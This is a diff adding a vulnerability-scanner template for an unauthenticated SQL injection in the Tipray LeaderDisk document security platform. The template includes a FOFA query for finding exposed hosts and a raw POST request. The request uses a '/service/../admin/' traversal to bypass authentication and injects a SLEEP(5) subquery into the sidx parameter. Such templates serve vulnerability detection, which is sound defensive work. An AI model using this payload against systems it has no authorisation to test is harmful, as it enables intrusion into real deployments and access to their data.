@@ -1,0 +1,39 @@
+id: tipray-leaderdisk-findforpage-sql-injection
+
+info:
+  name: 天锐绿盘云文档安全管理平台 dept/findForPage 前台SQL注入漏洞
+  author: Tjpan
+  severity: critical
+  classification:
+    cwe-id:
+      - 89
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+  tags: tipray, leaderdisk, sql-injection, time-based, unauth
+  metadata:
+    fofa-query: body="/lddsm/" || title="天锐绿盘" || title=="Tipray LeaderDisk"
+    product: 天锐绿盘云文档安全管理平台
+    vendor: 厦门天锐科技股份有限公司
+    version: "< V3.30"
+
+http:
+  - raw:
+      - |-
+        @timeout: 30s
+        POST /lddsm/service/../admin/dept/findForPage.do HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Language: zh-CN
+        Upgrade-Insecure-Requests: 1
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.6533.100 Safari/537.36
+        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+        Accept-Encoding: gzip, deflate, br
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+
+        page=1&rows=10&sidx=(SELECT%202005%20FROM%20(SELECT(SLEEP(5)))IEWh)
+
+    # /service/../admin/ 穿越到后台接口绕过鉴权；sidx 拼进 ORDER BY 触发 MySQL SLEEP(5)
+    matchers:
+      - type: dsl
+        dsl:
+          - status_code == 200 && duration>=5 && duration<=12
